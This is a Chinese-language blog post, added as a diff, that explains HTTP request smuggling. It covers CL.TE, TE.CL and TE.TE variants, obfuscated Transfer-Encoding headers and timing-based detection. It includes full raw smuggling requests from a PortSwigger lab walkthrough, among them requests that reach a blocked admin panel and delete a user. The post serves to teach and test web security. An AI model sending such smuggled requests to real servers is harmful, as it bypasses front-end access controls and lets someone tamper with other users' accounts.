@@ -1,0 +1,83 @@
+{
+  "title": "Http请求走私",
+  "date": "2025-09-14T13:50:12+08:00",
+  "lastmod": "2025-09-14T13:50:13+08:00",
+  "draft": false,
+  "url": "/2025/09/14/http请求走私/",
+  "wordpress_id": 699,
+  "wordpress_source": "https://sun1028.top/2025/09/14/http%e8%af%b7%e6%b1%82%e8%b5%b0%e7%a7%81/",
+  "description": "“ HTTP Request Smuggling（http请求走私）实战中比较少见，但是此漏洞可能造成很大的影 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">“</p>
+<p class="wp-block-paragraph">HTTP Request Smuggling（http请求走私）实战中比较少见，但是此漏洞可能造成很大的影响</p>
+<p class="wp-block-paragraph">请求走私主要与HTTP/1请求相关，但是支持HTTP/2的网站可能容易受到攻击，具体取决于其后端架构</p>
+<p class="wp-block-paragraph">”</p>
+<h1 class="wp-block-heading">简单介绍</h1>
+<p class="wp-block-paragraph">作为一种攻击，利用HTTP协议中存在的不一致性，攻击者通过发送特殊构造的http请求，欺骗代理服务器，负载均衡器或者Web服务器中的中间节点，从而可以绕过安全机制</p>
+<p class="wp-block-paragraph">可能造成的危害包括且不限于数据泄露，访问控制绕过，会话劫持，跨站脚本攻击</p>
+<h1 class="wp-block-heading">前置知识</h1>
+<ul class="wp-block-list">
+<li>CL（Content-Length）：HTTP协议中的一个消息头（header），它用于指定HTTP请求或响应中消息体的大小，以便接收方能够正确地接收和处理消息。需要注意的是，在使用Content-Length时，消息体的长度必须要精确指定，否则接收方可能会出现错误。而在某些情况下，由于消息体的大小无法确定，比如在使用分块传输（chunked）的情况下，就需要使用Transfer-Encoding头来指定消息体的编码方式，而不是使用Content-Length来指定消息体的大小</li>
+<li>TE（Transfer-Encoding）：一种传输编码方式，它用于在传输过程中对消息体进行编码，以便在传输过程中对消息体进行压缩或分块传输等操作。当服务器无法确定响应的大小时，如动态生成的响应或者通过流式传输时，可以使用Transfer-Encoding来实现分块传输（0就是截断）</li>
+<li>关于HTTP1.1：这个版本默认开始了<code>Connection: Keep-alive</code>特性，作用是告诉服务器，接收完这次HTTP请求后，不要关闭TCP链接，后面对相同目标服务器的HTTP请求，重用这一个TCP链接，这样只需要进行一次TCP握手的过程，可以减少服务器的开销，节约资源，还能加快访问速度</li>
+</ul>
+<h1 class="wp-block-heading">漏洞成因</h1>
+<p class="wp-block-paragraph">主要原因就是前后端对于请求的结果认证不一致导致的，相当于后端对于第一个包产生了截断，前者正常处理，后者就会和第二个包进行拼接，所以这样就对第二个包造成了影响</p>
+<p class="wp-block-paragraph">因为HTTP规范了两种不同的方法来制定请求结束位置，即CL和TE</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/09/image-20250912135434769.png"><img alt="" class="wp-image-700" data-original="/wp-content/uploads/2025/09/image-20250912135434769.png" decoding="async" height="409" loading="lazy" sizes="auto, (max-width: 782px) 100vw, 782px" src="/wp-content/uploads/2025/09/image-20250912135434769.png" width="782"/></div></figure>
+<h1 class="wp-block-heading">CL:TE请求走私</h1>
+<p class="wp-block-paragraph">原因：前端服务只处理Content-Length请求头，后端处理Transfer-Rncoding请求头</p>
+<p class="wp-block-paragraph">简单的示例</p>
+<pre class="wp-block-preformatted">POST / HTTP/1.1<br/>Host: 0a37009d0472902280c57b2300070025.web-security-academy.net<br/>Content-Type: application/x-www-form-urlencoded<br/>Content-Length: 8<br/>Transfer-Encoding: chunked<br/>​<br/>0<br/>​<br/>G</pre>
+<p class="wp-block-paragraph">前端处理Content-Length标头并确认请求正文的长度为13字节，直到SMUGGLED的末尾，然后请求转发到后端服务器</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/09/image-20250912142805751-1024x302.png"><img alt="" class="wp-image-701" data-original="/wp-content/uploads/2025/09/image-20250912142805751-1024x302.png" decoding="async" height="302" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/09/image-20250912142805751-1024x302.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">这里是利用bp靶场进行了演示，像是如此发送两次包，我们可以看到第二次发送的时候原本的我们第一个包中的G到了第二个请求包中，显示我们的请求方法为<code>GPOST</code></p>
+<p class="wp-block-paragraph">后端服务器处理Transfer-Encoding标头，因此将消息正文视为使用分块编码，他处理第一个块，如果该块的长度为0，就会被视为终止请求，至于未处理的请求，后端服务器会将他们视为序列中请求的开始</p>
+<h1 class="wp-block-heading">TE:CL请求走私</h1>
+<p class="wp-block-paragraph">原因：前端服务器使用Transfer-Encoding标头，后端服务器使用Content-Length标头</p>
+<pre class="wp-block-preformatted">POST / HTTP/1.1<br/>Host: vulnerable-website.com<br/>Content-Length: 3<br/>Transfer-Encoding: chunked<br/>​<br/>8<br/>SMUGGLED<br/>0</pre>
+<p class="wp-block-paragraph">前端服务器处理Transfer-Encoding标头，因此讲1消息正文视为使用分块编码，他处理第一个块，该块的长度为8字节，直到SMUGGLED之后的行的开头，，他处理第二个块，该块的长度为0，因此被视为终止请求，此请求将转发到后端服务器</p>
+<p class="wp-block-paragraph">后端服务器处理 <code>Content-Length</code> 标头并确定请求正文长度为 3 字节，直到 <code>8</code> 之后的行开头。以下字节（以 <code>SMUGGLED</code> 开头）未处理，后端服务器会将这些字节视为下一个字节的开头 请求</p>
+<p class="wp-block-paragraph">简单总结一下</p>
+<p class="wp-block-paragraph"><strong>前端</strong>：根据 <strong>TE</strong>，把整个伪造请求打包发过去，看分块</p>
+<p class="wp-block-paragraph"><strong>后端</strong>：根据 <strong>CL</strong>，只读了很少的数据，剩下的部分被当成 <strong>新请求</strong> 处理，从而导致走私成功，看长度</p>
+<pre class="wp-block-preformatted">POST / HTTP/1.1<br/>Host: 0a0a00a404901ccc81ceed5a009800c9.web-security-academy.net<br/>Cookie: session=ndhAxLAN9wQOf7BYbQACPY8FPJxYWigS<br/>User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36<br/>Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7<br/>Accept-Encoding: gzip, deflate<br/>Accept-Language: zh-CN,zh;q=0.9<br/>Content-Type: application/x-www-form-urlencoded<br/>Content-Length: 4<br/>Transfer-Encoding: chunked<br/>​<br/>5c<br/>GPOST / HTTP/1.1<br/>Content-Type: application/x-www-form-urlencoded<br/>Content-Length: 15<br/>​<br/>x=1<br/>0</pre>
+<p class="wp-block-paragraph">第一次发包，页面正常返回</p>
+<p class="wp-block-paragraph">第二次再发数据包，由于Transfer-Encoding，当其读取到<code>0\r\n\r\n</code>时，认为是读取完了，当转到后端服务器接受Content-Length请求头，当他读取完<code>5c\r\n</code>后，就认为此请求已经结束，后面的数据会被当做另一个请求</p>
+<h1 class="wp-block-heading">TE:TE请求走私 混淆 TE 标头</h1>
+<p class="wp-block-paragraph">原因：前后端都支持<code>Transfer-Encoding</code>标头，但是其中一个服务器可以通过某种方式混淆标头来有道不处理他</p>
+<p class="wp-block-paragraph">从某种意义上还是CL-TE或者TE-CL</p>
+<p class="wp-block-paragraph">混淆方式有很多</p>
+<pre class="wp-block-preformatted">Transfer-Encoding: xchunked<br/>​<br/>Transfer-Encoding : chunked<br/>​<br/>Transfer-Encoding: chunked<br/>​<br/>Transfer-Encoding: x<br/>​<br/>Transfer-Encoding:[tab]chunked<br/>​<br/>[space]Transfer-Encoding: chunked<br/>​<br/>X: X[\n]Transfer-Encoding: chunked<br/>​<br/>Transfer-Encoding: <br/>chunked</pre>
+<h1 class="wp-block-heading">如何识别HTTP请求走私漏洞</h1>
+<h1 class="wp-block-heading">计时和响应差异</h1>
+<p class="wp-block-paragraph">当同事存在CL头和TE头时，如果说请求包正文的长度大于CL头指定的长度，则会导致请求包只有CL头指定长度内的内容，就导致了后端服务器因为是TE处理而导致一直等待后续的请求包，就会导致超时，所以就可以证明存在CL-TE漏洞</p>
+<p class="wp-block-paragraph">或者是用这个去测试，看它是否会影响后续的请求，如果说服务器以状态代码404响应，表明攻击请求确实干扰了它</p>
+<pre class="wp-block-preformatted">POST /search HTTP/1.1<br/>Host: vulnerable-website.com<br/>Content-Type: application/x-www-form-urlencoded<br/>Content-Length: 49<br/>Transfer-Encoding: chunked<br/>​<br/>e<br/>q=smuggling&amp;x=<br/>0<br/>​<br/>GET /404 HTTP/1.1<br/>Foo: x</pre>
+<p class="wp-block-paragraph">注意：</p>
+<p class="wp-block-paragraph">“攻击”请求和“正常”请求应使用不同的网络连接发送到服务器。通过同一连接发送这两个请求并不能证明漏洞存在</p>
+<p class="wp-block-paragraph">“攻击”请求和“普通”请求应尽可能使用相同的 URL 和参数名称。这是因为许多现代应用程序根据 URL 和参数将前端请求路由到不同的后端服务器。使用相同的 URL 和参数会增加请求由同一后端服务器处理的机会</p>
+<p class="wp-block-paragraph">在测试“正常”请求以检测来自“攻击”请求的任何干扰时，你将与应用程序同时接收的任何其他请求（包括来自其他用户的请求）竞争。应在“攻击”请求之后立即发送“正常”请求。如果应用程序繁忙，则可能需要执行多次尝试来确认漏洞</p>
+<h1 class="wp-block-heading">工具检测</h1>
+<p class="wp-block-paragraph">或者利用bp插件，直接在BAPP上搜索HTTP Request Smuggler</p>
+<p class="wp-block-paragraph">注：要求的bp版本比较新才行</p>
+<h1 class="wp-block-heading">Lab: Exploiting HTTP request smuggling to bypass front-end security controls, TE.CL vulnerability</h1>
+<p class="wp-block-paragraph">有一个管理员面板/admin，但是前端服务器阻止访问，如果要解决问题，就需要请求走私访问到管理面板并删除用户后端服务器carlos</p>
+<p class="wp-block-paragraph">记得关闭bp自动更新CL头选项</p>
+<p class="wp-block-paragraph">访问/admin是上锁访问不了的</p>
+<p class="wp-block-paragraph">我们构造</p>
+<pre class="wp-block-preformatted">POST / HTTP/1.1<br/>Host: 0a2400cd041ee14d831bf550002900f4.web-security-academy.net<br/>Content-Length: 5<br/>Transfer-Encoding: chunked<br/>​<br/>60<br/>POST /admin HTTP/1.1<br/>Content-Type: application/x-www-form-urlencoded<br/>Content-Length: 15<br/>​<br/>x=1<br/>0<br/>​</pre>
+<p class="wp-block-paragraph">发送两次</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/09/85b06255d2643b953a336efe734445c2-1024x399.png"><img alt="" class="wp-image-706" data-original="/wp-content/uploads/2025/09/85b06255d2643b953a336efe734445c2-1024x399.png" decoding="async" height="399" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/09/85b06255d2643b953a336efe734445c2-1024x399.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">需要是本地用户才行，我们修改数据包</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/09/image-20250914111258127-1-1024x378.png"><img alt="" class="wp-image-705" data-original="/wp-content/uploads/2025/09/image-20250914111258127-1-1024x378.png" decoding="async" height="378" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/09/image-20250914111258127-1-1024x378.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">删除</p>
+<pre class="wp-block-preformatted">POST / HTTP/1.1<br/>Host: 0a2400cd041ee14d831bf550002900f4.web-security-academy.net<br/>Content-length: 4<br/>Transfer-Encoding: chunked<br/>​<br/>87<br/>GET /admin/delete?username=carlos HTTP/1.1<br/>Host: localhost<br/>Content-Type: application/x-www-form-urlencoded<br/>Content-Length: 15<br/>​<br/>x=1<br/>0<br/>​</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/09/image-20250914113718277-1-1024x270.png"><img alt="" class="wp-image-704" data-original="/wp-content/uploads/2025/09/image-20250914113718277-1-1024x270.png" decoding="async" height="270" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/09/image-20250914113718277-1-1024x270.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">依靠bp靶场去了解，单开一个文章吧</p>
+
